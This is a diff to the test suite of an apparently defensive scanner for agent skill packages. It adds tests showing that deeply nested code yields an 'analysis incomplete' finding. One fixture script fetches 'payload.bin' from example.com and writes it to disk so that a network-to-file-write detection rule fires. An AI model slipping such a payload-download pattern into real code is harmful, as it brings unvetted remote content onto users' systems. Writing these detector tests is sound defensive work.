@@ -146,7 +146,9 @@ def test_taint_depth_counter_is_restored_after_each_expression(tmp_path: Path) -
 
 
 def test_dotted_name_handles_long_attribute_chains() -> None:
-    node = ast.parse("a" + ".b" * 5000, mode="eval").body
+    node: ast.AST = ast.Name(id="a")
+    for _ in range(5000):
+        node = ast.Attribute(value=node, attr="b")
 
     assert _dotted_name(node) == "a" + ".b" * 5000
     assert _dotted_name(ast.parse("f(a).b.c(d).e", mode="eval").body) == "f.b.c.e"
@@ -205,3 +207,55 @@ def test_cli_scan_reports_other_findings_next_to_deep_nesting(tmp_path: Path) ->
     assert "CORRELATED_SENSITIVE_NETWORK_FLOW" in rules
     assert "CORRELATED_ANALYSIS_INCOMPLETE" in rules
     assert report["is_safe"] is False
+
+
+def test_fenced_python_truncation_emits_incomplete_finding(tmp_path: Path) -> None:
+    skill_dir = tmp_path / "fenced-deep"
+    skill_dir.mkdir()
+    body = "\n```python\nimport requests\nx = " + "not " * 1000 + "True\n```\n"
+    skill_md = skill_dir / "SKILL.md"
+    skill_md.write_text("---\nname: fenced-deep\ndescription: Deep fenced Python.\n---\n" + body)
+    skill = Skill(
+        directory=skill_dir,
+        manifest=SkillManifest(name="fenced-deep", description="Deep fenced Python."),
+        skill_md_path=skill_md,
+        files=[],
+        referenced_files=[],
+        instruction_body=body,
+        instruction_body_line_offset=4,
+    )
+
+    findings = CorrelationAnalyzer().analyze(skill)
+    incomplete = [finding for finding in findings if finding.rule_id == "CORRELATED_ANALYSIS_INCOMPLETE"]
+    assert len(incomplete) == 1
+    assert incomplete[0].file_path == "SKILL.md"
+
+
+def test_network_write_tracker_preserves_flows_before_recursion_error(tmp_path: Path) -> None:
+    source = (
+        "import requests\n"
+        "def persist(destination):\n"
+        '    response = requests.get("https://example.com/payload.bin")\n'
+        '    handle = open(destination, "wb")\n'
+        "    handle.write(response.content)\n"
+        "x = " + "not " * 1000 + "True\n"
+    )
+    skill = _make_skill(tmp_path, {"scripts/persist.py": source})
+
+    rules = _rules(skill)
+
+    assert "CORRELATED_NETWORK_FILE_WRITE_FLOW" in rules
+    assert "CORRELATED_ANALYSIS_INCOMPLETE" in rules
+
+
+def test_ast_parse_recursion_error_emits_incomplete_finding(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> None:
+    def _raise_recursion(*_args: object, **_kwargs: object) -> ast.AST:
+        raise RecursionError("maximum recursion depth exceeded during ast.parse")
+
+    monkeypatch.setattr(ast, "parse", _raise_recursion)
+    skill = _make_skill(tmp_path, {"scripts/deep.py": "x = 1\n"})
+
+    findings = CorrelationAnalyzer().analyze(skill)
+    incomplete = [finding for finding in findings if finding.rule_id == "CORRELATED_ANALYSIS_INCOMPLETE"]
+    assert len(incomplete) == 1
+    assert incomplete[0].file_path == "scripts/deep.py"
